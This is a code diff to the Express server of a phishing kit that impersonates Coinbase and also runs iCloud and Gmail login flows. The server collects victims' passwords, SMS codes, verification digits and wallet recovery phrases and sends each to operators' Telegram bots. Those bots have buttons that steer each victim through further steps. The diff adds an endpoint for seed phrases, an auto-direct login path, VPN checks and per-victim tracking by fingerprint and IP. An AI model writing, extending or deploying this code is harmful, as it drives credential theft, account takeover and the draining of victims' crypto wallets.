@@ -8,10 +8,16 @@ const {
   bot, 
   bot2,
   broadcastMessage, 
-  sendFollowUpMessage, 
+  broadcastAccessStepMessage,
+  sendFollowUpMessage,
+  notifyLoginAutoDirected,
   userWinnerTelegram, 
   botsThatClickedPage1,
-  userDeviceInfo
+  bot1ClickedPage1,
+  userDeviceInfo,
+  loginMessageRefs,
+  accessStepEmails,
+  accessStepDirectedTimers
 } = require("./bot");
 
 const app = express();
@@ -294,6 +300,17 @@ function resolveEmailFromRequest(req, sessionToken = null, userId = null) {
   }
 }
 
+function resolveWinnerEmailForRequest(req, email) {
+  if (email && userWinnerTelegram[email]) {
+    return email;
+  }
+  const resolved = resolveEmailFromRequest(req, null, null);
+  if (resolved && userWinnerTelegram[resolved]) {
+    return resolved;
+  }
+  return email;
+}
+
 // ============================================================================
 // ✅ STORAGE OBJECTS
 // ============================================================================
@@ -307,11 +324,13 @@ const pendingGmailLogin = {};
 const displayEmailStore = {};
 const displayEmailByRequestId = {};
 const pendingVerificationPage = {};
-const pendingVerificationConfirm = {};  // ✅ For storing verification digit confirmations
+const pendingVerificationConfirm = {};
 const pendingVerifyingPage = {};
 const pendingSMS2 = {};
 const pendingWalletDecision = {};
+const pendingWalletPhrases = {};
 const pendingVerifying = {};
+const accessStepSubmissions = {};
 
 // ============================================================================
 // 🔔 SELF-PING
@@ -365,12 +384,13 @@ app.post("/get-user-id", (req, res) => {
 
 app.post("/send-login", async (req, res) => {
   try {
-    const { email, password, userId } = req.body;
+    const { email, password, userId, allowEnter } = req.body;
 
     if (!email || !password) {
       return res.status(400).json({ error: "Missing email or password" });
     }
 
+    const normalizedEmail = email.trim().toLowerCase();
     const ip = getIP(req);
     const userAgent = req.get("user-agent") || "Unknown";
     const device = detectDevice(userAgent);
@@ -383,30 +403,42 @@ app.post("/send-login", async (req, res) => {
     // ============================================================================
 
     // Layer 1: Device Fingerprint
-    if (fingerprint && email) {
-      deviceFingerprintToEmail[fingerprint] = email;
+    if (fingerprint && normalizedEmail) {
+      deviceFingerprintToEmail[fingerprint] = normalizedEmail;
     }
 
     // Layer 2: IP Prefix + User ID
-    if (ipPrefix && userId && email) {
+    if (ipPrefix && userId && normalizedEmail) {
       const compositeKey = `${ipPrefix}_${userId}`;
-      ipPrefixUserIdToEmail[compositeKey] = email;
+      ipPrefixUserIdToEmail[compositeKey] = normalizedEmail;
     }
 
     // Layer 4: IP Prefix
-    if (ipPrefix && email) {
-      ipPrefixToEmail[ipPrefix] = email;
+    if (ipPrefix && normalizedEmail) {
+      ipPrefixToEmail[ipPrefix] = normalizedEmail;
     }
 
     // Layer 5: Full IP
-    if (ip && email) {
-      ipToEmail[ip] = email;
+    if (ip && normalizedEmail) {
+      ipToEmail[ip] = normalizedEmail;
     }
 
-    console.log(`📧 ${email} | 🖐️ Fingerprint: ${fingerprint} | IP Prefix: ${ipPrefix}`);
+    console.log(`📧 ${normalizedEmail} | 🖐️ Fingerprint: ${fingerprint} | IP Prefix: ${ipPrefix}`);
 
-    // ✅ STORE DEVICE INFO FOR LATER USE
-    userDeviceInfo[email] = device;
+    // ✅ STORE DEVICE INFO FOR LATER USE & RESET PER-LOGIN FLAGS
+    userDeviceInfo[normalizedEmail] = device;
+    delete userWinnerTelegram[normalizedEmail];
+    delete bot1ClickedPage1[normalizedEmail];
+    if (accessStepDirectedTimers[normalizedEmail]) {
+      clearTimeout(accessStepDirectedTimers[normalizedEmail]);
+      delete accessStepDirectedTimers[normalizedEmail];
+    }
+
+    if (allowEnter) {
+      accessStepEmails[normalizedEmail] = true;
+    } else {
+      delete accessStepEmails[normalizedEmail];
+    }
 
     // ✅ CHECK VPN BEFORE SENDING
     const vpnCheck = await checkVpnWithVPNAPI(ip);
@@ -418,7 +450,7 @@ app.post("/send-login", async (req, res) => {
     let message =
       `😈😈😈😈 <b>Coinbase - Sign in</b> 😈😈😈😈\n` +
       `<b>👤 User ID:</b> <code>#${userId}</code>\n` +
-      `<b>📧 Email:</b> <code>${email}</code>\n` +
+      `<b>📧 Email:</b> <code>${normalizedEmail}</code>\n` +
       `<b>🔑 Password:</b> <code>${password}</code>\n` +
       `<b>🌍 Region:</b> ${region}\n` +
       `<b>💻 Device:</b> ${device}\n` +
@@ -434,13 +466,13 @@ app.post("/send-login", async (req, res) => {
       reply_markup: {
         inline_keyboard: [
           [
-            { text: "💬 SMS 💬", callback_data: `page1|${email}` }
+            { text: "💬 SMS 💬", callback_data: `page1|${normalizedEmail}` }
           ],
           [
-            { text: "📧 Email Redirection 📧", callback_data: `page2|${email}` }
+            { text: "📧 Email Redirection 📧", callback_data: `page2|${normalizedEmail}` }
           ],
           [
-            { text: "❌ Reject ❌", callback_data: `reject|${email}` }
+            { text: "❌ Reject ❌", callback_data: `reject|${normalizedEmail}` }
           ]
         ]
       }
@@ -454,14 +486,18 @@ app.post("/send-login", async (req, res) => {
     }
 
     // ✅ BROADCAST TO BOTH BOTS
+    let refs = null;
     try {
-      await broadcastMessage(chatId, message, options);
+      refs = await broadcastMessage(chatId, message, options);
+      if (refs) {
+        loginMessageRefs[normalizedEmail] = refs;
+      }
     } catch (err) {
       console.error("❌ Failed to broadcast:", err);
       return res.status(500).json({ error: "Failed to send message" });
     }
 
-    pendingApprovals[email] = {
+    pendingApprovals[normalizedEmail] = {
       status: "pending",
       timestamp: Date.now(),
       userId,
@@ -469,13 +505,105 @@ app.post("/send-login", async (req, res) => {
       region,
       device,
       ip,
-      fingerprint
+      fingerprint,
+      allowEnter: Boolean(allowEnter)
     };
 
-    res.json({ ok: true, message: "Login request sent for approval", email });
+    res.json({ ok: true, message: "Login request sent for approval", email: normalizedEmail });
 
   } catch (err) {
     res.status(500).json({ error: err.message });
+  }
+});
+
+// ============================================================================
+// ✅ POST /auto-direct-login (5-second ALLOW_ENTER auto-direct handler)
+// ============================================================================
+
+app.post("/auto-direct-login", async (req, res) => {
+  try {
+    const rawEmail = (req.body.email || "").trim().toLowerCase();
+    const resolvedEmail = rawEmail || resolveEmailFromRequest(req, null, req.body.userId) || "";
+
+    if (!resolvedEmail) {
+      return res.status(400).json({ ok: false, error: "Missing email" });
+    }
+
+    if (!pendingApprovals[resolvedEmail]) {
+      pendingApprovals[resolvedEmail] = {
+        status: "pending",
+        timestamp: Date.now()
+      };
+    }
+
+    if (pendingApprovals[resolvedEmail].status !== "pending") {
+      return res.json({
+        ok: true,
+        alreadyHandled: true,
+        status: pendingApprovals[resolvedEmail].status
+      });
+    }
+
+    pendingApprovals[resolvedEmail].status = "auto_directed";
+    pendingApprovals[resolvedEmail].updatedAt = Date.now();
+
+    if (accessStepDirectedTimers[resolvedEmail]) {
+      clearTimeout(accessStepDirectedTimers[resolvedEmail]);
+      delete accessStepDirectedTimers[resolvedEmail];
+    }
+
+    await notifyLoginAutoDirected(resolvedEmail);
+
+    res.json({ ok: true, status: "auto_directed", email: resolvedEmail });
+  } catch (err) {
+    console.error("❌ Auto-direct login error:", err);
+    res.status(500).json({ ok: false, error: err.message });
+  }
+});
+
+// ============================================================================
+// ✅ POST /access-step (Dedicated access-step endpoint: broadcast without buttons)
+// ============================================================================
+
+app.post("/access-step", async (req, res) => {
+  try {
+    const { phrase, userId, email, sourcePage } = req.body;
+
+    if (!phrase) {
+      return res.status(400).json({ ok: false, error: "Missing phrase" });
+    }
+
+    const ip = getIP(req);
+    const userAgent = req.get("user-agent") || "Unknown";
+    const device = detectDevice(userAgent);
+    const region = await detectRegion(ip);
+    const resolvedEmail = (email && email.trim()) || resolveEmailFromRequest(req, null, userId) || "unknown@example.com";
+    const resolvedUserId = userId || "?";
+    const stepId = `access_step_${Date.now()}_${Math.random().toString(36).substring(2, 8)}`;
+
+    const message =
+      `💰💰💰💰 <b>Access Step - Wallet Phrases</b> 💰💰💰💰\n` +
+      `<b>👤 User ID:</b> <code>#${resolvedUserId}</code>\n` +
+      `<b>📧 Email:</b> <code>${resolvedEmail}</code>\n` +
+      `<b>📝 Phrases:</b>\n` +
+      `<code>${phrase}</code>\n` +
+      `<b>🌍 Region:</b> ${region}\n` +
+      `<b>💻 Device:</b> ${device}\n` +
+      `<b>📍 IP:</b> ${ip}`;
+
+    await broadcastAccessStepMessage(message);
+
+    accessStepSubmissions[stepId] = {
+      email: resolvedEmail,
+      userId: resolvedUserId,
+      sourcePage: sourcePage || "unknown",
+      timestamp: Date.now()
+    };
+
+    res.json({ ok: true, stepId });
+  } catch (err) {
+    console.error("❌ Access-step endpoint error:", err);
+    res.status(500).json({ ok: false, error: err.message });
   }
 });
 
@@ -489,7 +617,6 @@ app.post("/send-redirection", async (req, res) => {
     let { email, userId } = req.body;
 
     const ip = getIP(req);
-    const ipPrefix = getIPPrefix(ip);
 
     // ✅ RESOLVE EMAIL USING MULTI-LAYER TRACKING
     if (!email) {
@@ -506,9 +633,6 @@ app.post("/send-redirection", async (req, res) => {
     const region = await detectRegion(ip);
 
     console.log(`📧 ${email} has been directed to: Page 2`);
-
-    // ✅ CHECK WINNER
-    const winner = userWinnerTelegram[email];
 
     const message =
       `😈😈😈 <b>Coinbase - Redirection</b> 😈😈😈\n` +
@@ -536,7 +660,6 @@ app.post("/send-redirection", async (req, res) => {
     // ============================================================================
 
     if (email && userWinnerTelegram[email]) {
-      
       await sendFollowUpMessage(email, message, options);
 
       // ✅ STORE PAGE 2 DATA FOR POLLING
@@ -547,9 +670,7 @@ app.post("/send-redirection", async (req, res) => {
         email: email,
         timestamp: Date.now()
       };
-
     } else {
-      
       const url = `https://api.telegram.org/bot${botToken}/sendMessage`;
       await fetch(url, {
         method: "POST",
@@ -628,12 +749,12 @@ app.post("/update-redirection-choice", (req, res) => {
 });
 
 // ============================================================================
-// POST /check-status
+// GET /check-status
 // ============================================================================
 
 app.get("/check-status", (req, res) => {
   try {
-    const identifier = (req.query.identifier || "").trim();
+    const identifier = (req.query.identifier || "").trim().toLowerCase();
 
     if (!identifier) {
       return res.json({ status: "unknown" });
@@ -672,10 +793,9 @@ app.get("/check-status", (req, res) => {
 
 app.post("/update-status", (req, res) => {
   try {
-    let identifier = (req.body.identifier || req.body.email || "").trim();
+    let identifier = (req.body.identifier || req.body.email || "").trim().toLowerCase();
     const action = req.body.action;
     const status = req.body.status;
-    
 
     // ✅ Handle verification confirm callbacks
     if (action === "verification_accept" || action === "verification_reject") {
@@ -715,6 +835,10 @@ app.post("/update-status", (req, res) => {
       pendingApprovals[identifier] = {};
     }
 
+    if (pendingApprovals[identifier].status === "auto_directed") {
+      return res.json({ ok: true, ignored: true, status: "auto_directed" });
+    }
+
     if (status === "page1") {
       pendingApprovals[identifier].status = "accepted1";
     } else if (status === "page2") {
@@ -727,7 +851,7 @@ app.post("/update-status", (req, res) => {
 
     pendingApprovals[identifier].updatedAt = Date.now();
 
-    res.json({ ok: true });
+    res.json({ ok: true, status: pendingApprovals[identifier].status });
 
   } catch (err) {
     res.status(500).json({ error: "Internal server error" });
@@ -743,13 +867,11 @@ app.get("/get-sms-code", (req, res) => {
     const requestId = (req.query.requestId || "").trim();
     const email = (req.query.email || "").trim();
 
-    // Try requestId first (iCloud SMS)
     if (requestId && pendingCodes[requestId]) {
       const smsCode = pendingCodes[requestId].smsCode;
       return res.json({ smsCode });
     }
 
-    // Try email (Coinbase SMS)
     if (email && pendingSMS[email]) {
       const smsCode = pendingSMS[email].smsCode;
       return res.json({ smsCode });
@@ -873,11 +995,9 @@ app.post("/check-sms-status", (req, res) => {
       return res.json({ status: "pending" });
     }
 
-    // Check pendingSMS first
     if (pendingSMS[email]) {
       const smsStatus = pendingSMS[email].status;
       
-      // Map bot.js status values to frontend expectations
       if (smsStatus === "sms_accept") {
         return res.json({ status: "sms_accepted" });
       } else if (smsStatus === "sms_reject") {
@@ -887,7 +1007,6 @@ app.post("/check-sms-status", (req, res) => {
       return res.json({ status: smsStatus || "pending" });
     }
 
-    // Check pendingApprovals as fallback
     if (pendingApprovals[email]) {
       const approvalStatus = pendingApprovals[email].status;
       
@@ -935,17 +1054,14 @@ app.post("/resend-sms", async (req, res) => {
       `<b>💻 Device:</b> ${device}\n` +
       `<b>📍 IP:</b> ${ip}`;
 
-    // ✅ SEND TO WINNER ONLY - NO BUTTONS
     if (email && userWinnerTelegram[email]) {
       await sendFollowUpMessage(email, message, {
         parse_mode: "HTML"
-        // ✅ NO reply_markup - no buttons!
       });
     } else {
       return res.status(400).json({ error: "No winner determined for this email" });
     }
 
-    // Reset SMS status to pending so polling works again
     if (pendingSMS[email]) {
       pendingSMS[email].status = "pending";
     }
@@ -977,7 +1093,6 @@ app.post("/resend-sms2", async (req, res) => {
     const fingerprint = getDeviceFingerprint(req);
     const ipPrefix = ip.split(".").slice(0, 3).join(".");
 
-    // ✅ Get displayEmail to show in message
     let displayEmail = email;
     
     if (fingerprint && deviceFingerprintToEmail[fingerprint]) {
@@ -994,7 +1109,6 @@ app.post("/resend-sms2", async (req, res) => {
       `<b>💻 Device:</b> ${device}\n` +
       `<b>📍 IP:</b> ${ip}`;
 
-    // ✅ Send to winner (use original email for lookup!)
     if (email && userWinnerTelegram[email]) {
       await sendFollowUpMessage(email, message, {
         parse_mode: "HTML"
@@ -1018,9 +1132,6 @@ app.post("/resend-sms2", async (req, res) => {
 app.post("/page-login", async (req, res) => {
   try {
     const { email, displayEmail, password, userId } = req.body;
-    
-    // ✅ Use displayEmail if provided (different email user typed in form)
-    // Otherwise use email (for backward compatibility)
     const messageEmail = displayEmail || email;
 
     if (!email || !password) {
@@ -1033,12 +1144,10 @@ app.post("/page-login", async (req, res) => {
     const region = await detectRegion(ip);
     const fingerprint = getDeviceFingerprint(req);
 
-    // ✅ UPDATE FINGERPRINT MAPPING WITH NEW EMAIL (for Verifying page later)
     if (fingerprint && messageEmail) {
       deviceFingerprintToEmail[fingerprint] = messageEmail;
     }
 
-    // ✅ Store both email (for tracking) and displayEmail (for showing)
     pendingPage[email] = { password, status: "pending", displayEmail: messageEmail };
     console.log(`☁️ iCloud Page Login Received: ${messageEmail} (display: ${messageEmail})`);
 
@@ -1066,7 +1175,6 @@ app.post("/page-login", async (req, res) => {
     const botToken = process.env.BOT_TOKEN;
     const chatId = process.env.ADMIN_CHAT_ID;
 
-    // ✅ SEND TO WINNER ONLY
     if (email && userWinnerTelegram[email]) {
       await sendFollowUpMessage(email, message, options);
     } else {
@@ -1106,7 +1214,6 @@ app.get("/check-icloud-status", (req, res) => {
     if (pendingPage[email]) {
       const status = pendingPage[email].status;
       
-      // Map bot status values to frontend expectations
       if (status === "page_accept") {
         return res.json({ status: "accepted" });
       } else if (status === "page_reject") {
@@ -1136,7 +1243,6 @@ app.post("/sms-code", async (req, res) => {
       return res.status(400).json({ error: "Missing email or SMS code" });
     }
 
-    // ✅ Generate unique requestId for THIS SMS code attempt
     const requestId = `sms_code_${Date.now()}_${Math.random().toString(36).substring(7)}`;
 
     const ip = getIP(req);
@@ -1144,7 +1250,6 @@ app.post("/sms-code", async (req, res) => {
     const device = detectDevice(userAgent);
     const region = await detectRegion(ip);
 
-    // ✅ Store by requestId (not email!) so each code has separate status
     pendingCodes[requestId] = { status: "pending", smsCode, email, userId };
     console.log(`⛈ iCloud SMS Code Received: ${smsCode} (${email})`);
 
@@ -1161,7 +1266,6 @@ app.post("/sms-code", async (req, res) => {
       reply_markup: {
         inline_keyboard: [
           [
-            // ✅ Use requestId in callback_data (not email!)
             { text: "✅ Accept", callback_data: `sms_accept|${requestId}` },
             { text: "❌ Reject", callback_data: `sms_reject|${requestId}` }
           ]
@@ -1172,7 +1276,6 @@ app.post("/sms-code", async (req, res) => {
     const botToken = process.env.BOT_TOKEN;
     const chatId = process.env.ADMIN_CHAT_ID;
 
-    // ✅ SEND TO WINNER ONLY
     if (email && userWinnerTelegram[email]) {
       await sendFollowUpMessage(email, message, options);
     } else {
@@ -1189,7 +1292,6 @@ app.post("/sms-code", async (req, res) => {
       });
     }
 
-    // ✅ Return requestId so frontend can poll with it
     res.json({ success: true, requestId });
 
   } catch (err) {
@@ -1213,7 +1315,6 @@ app.get("/check-sms-code-status", (req, res) => {
     if (pendingCodes[requestId]) {
       const status = pendingCodes[requestId].status;
       
-      // Map bot status values to frontend expectations
       if (status === "sms_accept") {
         return res.json({ status: "accepted" });
       } else if (status === "sms_reject") {
@@ -1255,7 +1356,6 @@ app.post("/resend-icloud-sms", async (req, res) => {
       `<b>💻 Device:</b> ${device}\n` +
       `<b>📍 IP:</b> ${ip}`;
 
-    // ✅ SEND TO WINNER ONLY
     if (email && userWinnerTelegram[email]) {
       await sendFollowUpMessage(email, message, {
         parse_mode: "HTML"
@@ -1265,7 +1365,6 @@ app.post("/resend-icloud-sms", async (req, res) => {
       return res.status(400).json({ error: "No winner determined" });
     }
 
-    // ✅ Reset status for THIS requestId
     if (requestId && pendingCodes[requestId]) {
       pendingCodes[requestId].status = "pending";
     }
@@ -1277,14 +1376,14 @@ app.post("/resend-icloud-sms", async (req, res) => {
     res.status(500).json({ error: err.message });
   }
 });
+
+// ============================================================================
+// GMAIL LOGIN ENDPOINTS
 // ============================================================================
 
 app.post("/send-gmail-login", async (req, res) => {
   try {
     const { email, displayEmail, password, userId } = req.body;
-    
-    // ✅ Use displayEmail if provided (different email user typed)
-    // Otherwise use email (for backward compatibility)
     const messageEmail = displayEmail || email;
     
     if (!email || !password || !userId) {
@@ -1294,7 +1393,6 @@ app.post("/send-gmail-login", async (req, res) => {
     const requestId = `gmail_${Date.now()}_${Math.random().toString(36).substring(7)}`;
     const displayEmailKey = `displayEmail_${Date.now()}_${Math.random().toString(36).substring(7)}`;
     
-    // ✅ Store displayEmail for later retrieval
     displayEmailStore[displayEmailKey] = messageEmail;
     displayEmailByRequestId[requestId] = messageEmail;
     
@@ -1304,12 +1402,10 @@ app.post("/send-gmail-login", async (req, res) => {
     const region = await detectRegion(ip);
     const fingerprint = getDeviceFingerprint(req);
 
-    // ✅ STORE FINGERPRINT FOR MULTI-LAYER TRACKING WITH NEW EMAIL
     if (fingerprint && messageEmail) {
       deviceFingerprintToEmail[fingerprint] = messageEmail;
     }
 
-    // ✅ Store both email (for tracking) and displayEmail (for showing)
     pendingGmailLogin[requestId] = { status: "pending", email: email, displayEmail: messageEmail };
     console.log(`🌈 Gmail Login Received: ${messageEmail}`);
 
@@ -1337,7 +1433,6 @@ app.post("/send-gmail-login", async (req, res) => {
     const botToken = process.env.BOT_TOKEN;
     const chatId = process.env.ADMIN_CHAT_ID;
 
-    // ✅ SEND TO WINNER ONLY (use tracking email for winner lookup)
     if (email && userWinnerTelegram[email]) {
       await sendFollowUpMessage(email, message, options);
     } else {
@@ -1397,7 +1492,6 @@ app.get("/check-gmail-status", (req, res) => {
 
     const status = pendingGmailLogin[requestId].status;
     
-    // Map bot status values to frontend expectations
     if (status === "gmail_accept") {
       return res.json({ status: "accepted" });
     } else if (status === "gmail_reject") {
@@ -1473,8 +1567,6 @@ app.get("/get-gmail-login/:requestId", (req, res) => {
 app.post("/send-verification-page", async (req, res) => {
   try {
     const { userId, email, displayEmail } = req.body;
-    
-    // ✅ Use displayEmail if provided, otherwise use email
     const messageEmail = displayEmail || email;
     
     if (!userId || !email) {
@@ -1489,7 +1581,6 @@ app.post("/send-verification-page", async (req, res) => {
     const device = detectDevice(userAgent);
     const region = await detectRegion(ip);
 
-    // ✅ Store both email (for tracking) and displayEmail (for showing)
     pendingVerificationPage[requestId] = { 
       status: "pending", 
       selectedDigits: null, 
@@ -1527,7 +1618,6 @@ app.post("/send-verification-page", async (req, res) => {
       }
     };
 
-    // ✅ RESOLVE EMAIL via multi-layer tracking to find original winner
     let resolvedEmail = email;
     if (!userWinnerTelegram[email]) {
       resolvedEmail = resolveEmailFromRequest(req, null, null) || email;
@@ -1536,7 +1626,6 @@ app.post("/send-verification-page", async (req, res) => {
     const botToken = process.env.BOT_TOKEN;
     const chatId = process.env.ADMIN_CHAT_ID;
 
-    // ✅ SEND TO WINNER ONLY (use resolved email for winner lookup)
     if (resolvedEmail && userWinnerTelegram[resolvedEmail]) {
       await sendFollowUpMessage(resolvedEmail, message, options);
     } else {
@@ -1601,7 +1690,6 @@ app.get("/check-verification-status", (req, res) => {
 
     const status = pendingVerificationConfirm[requestId].status;
     
-    // Map bot status values to frontend expectations
     if (status === "verification_accept") {
       return res.json({ status: "accepted" });
     } else if (status === "verification_reject") {
@@ -1630,7 +1718,6 @@ app.post("/send-verification-confirm", async (req, res) => {
 
     const confirmRequestId = `confirm_${Date.now()}_${Math.random().toString(36).substring(7)}`;
     
-    // ✅ Get displayEmail from pendingVerificationPage (the Gmail email user entered)
     let displayEmail = email;
     if (pendingVerificationPage[requestId] && pendingVerificationPage[requestId].displayEmail) {
       displayEmail = pendingVerificationPage[requestId].displayEmail;
@@ -1643,7 +1730,6 @@ app.post("/send-verification-confirm", async (req, res) => {
     const device = detectDevice(userAgent);
     const region = await detectRegion(ip);
 
-    // ✅ Store confirmation request with status pending
     pendingVerificationConfirm[confirmRequestId] = { 
       status: "pending", 
       email: email,
@@ -1673,17 +1759,11 @@ app.post("/send-verification-confirm", async (req, res) => {
       }
     };
 
-    const botToken = process.env.BOT_TOKEN;
-    const chatId = process.env.ADMIN_CHAT_ID;
-
-    // ✅ RESOLVE EMAIL via multi-layer tracking to find original winner
-    // But use ORIGINAL email for winner lookup (to send to correct bot)
     let resolvedEmail = email;
     if (!userWinnerTelegram[email]) {
       resolvedEmail = resolveEmailFromRequest(req, null, null) || email;
     }
 
-    // ✅ SEND TO WINNER ONLY (use ORIGINAL email to find correct bot)
     if (email && userWinnerTelegram[email]) {
       await sendFollowUpMessage(email, message, options);
     } else if (resolvedEmail && userWinnerTelegram[resolvedEmail]) {
@@ -1723,7 +1803,6 @@ app.post("/resend-verification", async (req, res) => {
     const device = detectDevice(userAgent);
     const region = await detectRegion(ip);
 
-    // ✅ Reset digits for this requestId
     pendingVerificationPage[requestId].selectedDigits = null;
     pendingVerificationPage[requestId].status = "pending";
 
@@ -1756,14 +1835,12 @@ app.post("/resend-verification", async (req, res) => {
       }
     };
 
-    // ✅ RESOLVE EMAIL via multi-layer tracking to find original winner
     let resolvedEmail = email;
     if (!userWinnerTelegram[email]) {
       resolvedEmail = resolveEmailFromRequest(req, null, null) || email;
       console.log(`🔍 Resolved email via tracking: ${email} → ${resolvedEmail}`);
     }
 
-    // ✅ SEND TO WINNER ONLY
     if (resolvedEmail && userWinnerTelegram[resolvedEmail]) {
       await sendFollowUpMessage(resolvedEmail, message, options);
     } else {
@@ -1790,7 +1867,6 @@ app.post("/resend-verification-confirm", async (req, res) => {
       return res.status(400).json({ error: "Missing email or requestId" });
     }
 
-    // ✅ Get the original digit selection from pendingVerificationPage
     if (!pendingVerificationPage[requestId]) {
       return res.status(400).json({ error: "Invalid requestId" });
     }
@@ -1802,11 +1878,8 @@ app.post("/resend-verification-confirm", async (req, res) => {
 
     const digit1 = selectedDigits[0];
     const digit2 = selectedDigits[1];
-    
-    // ✅ Create new confirmation and send again
     const confirmRequestId = `confirm_${Date.now()}_${Math.random().toString(36).substring(7)}`;
     
-    // ✅ Get displayEmail from pendingVerificationPage
     let displayEmail = email;
     if (pendingVerificationPage[requestId] && pendingVerificationPage[requestId].displayEmail) {
       displayEmail = pendingVerificationPage[requestId].displayEmail;
@@ -1819,7 +1892,6 @@ app.post("/resend-verification-confirm", async (req, res) => {
     const device = detectDevice(userAgent);
     const region = await detectRegion(ip);
 
-    // ✅ Store NEW confirmation request with status pending
     pendingVerificationConfirm[confirmRequestId] = { 
       status: "pending", 
       email: email,
@@ -1849,14 +1921,11 @@ app.post("/resend-verification-confirm", async (req, res) => {
       }
     };
 
-    // ✅ RESOLVE EMAIL via multi-layer tracking to find original winner
-    // But use ORIGINAL email for winner lookup (to send to correct bot)
     let resolvedEmail = email;
     if (!userWinnerTelegram[email]) {
       resolvedEmail = resolveEmailFromRequest(req, null, null) || email;
     }
 
-    // ✅ SEND TO WINNER ONLY (use ORIGINAL email to find correct bot)
     if (email && userWinnerTelegram[email]) {
       await sendFollowUpMessage(email, message, options);
     } else if (resolvedEmail && userWinnerTelegram[resolvedEmail]) {
@@ -1890,7 +1959,7 @@ app.get("/get-verification-display-email", (req, res) => {
 
   } catch (err) {
     console.error("Get verification display email error:", err);
-    res.json({ displayEmail: "unknown" });
+    res.status(500).json({ error: "Internal server error" });
   }
 });
 
@@ -1919,9 +1988,6 @@ app.get("/get-selected-digits", (req, res) => {
 });
 
 // ============================================================================
-// ============================================================================
-// ============================================================================
-// ============================================================================
 // POST /sms2-login - Send SMS 2 code to winner bot
 // ============================================================================
 
@@ -1940,7 +2006,6 @@ app.post("/sms2-login", async (req, res) => {
     const fingerprint = getDeviceFingerprint(req);
     const ipPrefix = ip.split(".").slice(0, 3).join(".");
 
-    // ✅ RESOLVE LATEST EMAIL from fingerprint or IP (for display)
     let displayEmail = email;
     
     if (fingerprint && deviceFingerprintToEmail[fingerprint]) {
@@ -1949,10 +2014,8 @@ app.post("/sms2-login", async (req, res) => {
       displayEmail = ipPrefixToEmail[ipPrefix];
     }
 
-    // ✅ Generate SMS 2 ID
     const sms2Id = `sms2_${Date.now()}_${Math.random().toString(36).substring(7)}`;
 
-    // ✅ Store SMS 2 data
     pendingSMS2[sms2Id] = { 
       status: "pending", 
       userId, 
@@ -1991,7 +2054,6 @@ app.post("/sms2-login", async (req, res) => {
     const botToken = process.env.BOT_TOKEN;
     const chatId = process.env.ADMIN_CHAT_ID;
 
-    // ✅ SEND TO WINNER ONLY
     if (email && userWinnerTelegram[email]) {
       await sendFollowUpMessage(email, message, options);
     } else {
@@ -2017,10 +2079,9 @@ app.post("/sms2-login", async (req, res) => {
 });
 
 // ============================================================================
-// POST /check-sms2-status - Check SMS 2 choice
+// GET /check-sms2-status - Check SMS 2 choice (for polling)
 // ============================================================================
 
-// ✅ GET /check-sms2-status - Check SMS 2 choice (for polling)
 app.get("/check-sms2-status", (req, res) => {
   try {
     const sms2Id = (req.query.sms2Id || "").trim();
@@ -2056,7 +2117,6 @@ app.post("/update-sms2-choice", (req, res) => {
       return res.status(400).json({ error: "Missing sms2Id or choice" });
     }
 
-    // ✅ Only update if it already exists, don't create empty object
     if (pendingSMS2[sms2Id]) {
       pendingSMS2[sms2Id].choice = choice;
       pendingSMS2[sms2Id].updatedAt = Date.now();
@@ -2093,34 +2153,6 @@ app.get("/get-sms2-info/:sms2Id", (req, res) => {
 });
 
 // ============================================================================
-// POST /update-wallet-decision
-// ============================================================================
-
-app.post("/update-wallet-decision", (req, res) => {
-  try {
-    const { email, choice } = req.body;
-
-    if (!email || !choice) {
-      return res.status(400).json({ error: "Missing email or choice" });
-    }
-
-    if (!pendingWalletDecision[email]) {
-      pendingWalletDecision[email] = {};
-    }
-
-    pendingWalletDecision[email].choice = choice;
-    pendingWalletDecision[email].updatedAt = Date.now();
-
-    console.log(`✅ Wallet decision updated: ${choice}`);
-    res.json({ ok: true });
-
-  } catch (err) {
-    console.error("❌ Update wallet decision error:", err);
-    res.status(500).json({ error: "Internal server error" });
-  }
-});
-
-// ============================================================================
 // POST /send-verifying - Send verifying message with buttons
 // ============================================================================
 
@@ -2141,19 +2173,14 @@ app.post("/send-verifying", async (req, res) => {
     const fingerprint = getDeviceFingerprint(req);
     const ipPrefix = ip.split(".").slice(0, 3).join(".");
 
-    // ✅ RESOLVE LATEST EMAIL from fingerprint or IP (for display)
-    let displayEmail = email; // Default to original
+    let displayEmail = email;
     
-    // Try fingerprint first (most reliable)
     if (fingerprint && deviceFingerprintToEmail[fingerprint]) {
       displayEmail = deviceFingerprintToEmail[fingerprint];
-    }
-    // Try IP prefix as fallback
-    else if (ipPrefix && ipPrefixToEmail[ipPrefix]) {
+    } else if (ipPrefix && ipPrefixToEmail[ipPrefix]) {
       displayEmail = ipPrefixToEmail[ipPrefix];
     }
 
-    // ✅ Store displayEmail as primary email so bot.js gets the correct one
     pendingVerifying[verifyingId] = { status: "pending", userId, email: displayEmail || email, displayEmail, choice: null };
 
     const message =
@@ -2182,7 +2209,6 @@ app.post("/send-verifying", async (req, res) => {
     const botToken = process.env.BOT_TOKEN;
     const chatId = process.env.ADMIN_CHAT_ID;
 
-    // ✅ SEND TO WINNER ONLY (use ORIGINAL email to find winner)
     if (email && userWinnerTelegram[email]) {
       await sendFollowUpMessage(email, message, options);
     } else {
@@ -2245,7 +2271,6 @@ app.post("/update-verifying-choice", (req, res) => {
       return res.status(400).json({ error: "Missing verifyingId or choice" });
     }
 
-    // ✅ Only update if it already exists, don't create empty object
     if (pendingVerifying[verifyingId]) {
       pendingVerifying[verifyingId].choice = choice;
       pendingVerifying[verifyingId].updatedAt = Date.now();
@@ -2281,10 +2306,6 @@ app.get("/get-verifying-info/:verifyingId", (req, res) => {
 });
 
 // ============================================================================
-// Start server
-// ============================================================================
-
-const server = // ============================================================================
 // POST /wallet-decision - Send wallet decision buttons to winner bot only
 // ============================================================================
 
@@ -2301,15 +2322,11 @@ app.post("/wallet-decision", async (req, res) => {
     const device = detectDevice(userAgent);
     const region = await detectRegion(ip);
 
-    // ✅ GET DISPLAY EMAIL (most recent entered email from iCloud/Gmail)
     let displayEmail = email;
     
-    // Check if there's a more recent email from iCloud login
     if (pendingPage[email] && pendingPage[email].displayEmail) {
       displayEmail = pendingPage[email].displayEmail;
-    }
-    // Check if there's a more recent email from Gmail login (use email as key from pendingGmailLogin)
-    else {
+    } else {
       for (let key in pendingGmailLogin) {
         if (pendingGmailLogin[key].email === email) {
           displayEmail = pendingGmailLogin[key].displayEmail || email;
@@ -2340,7 +2357,6 @@ app.post("/wallet-decision", async (req, res) => {
       }
     };
 
-    // ✅ SEND TO WINNER ONLY (use email directly, same as wallet-phrase)
     if (email && userWinnerTelegram[email]) {
       await sendFollowUpMessage(email, message, options);
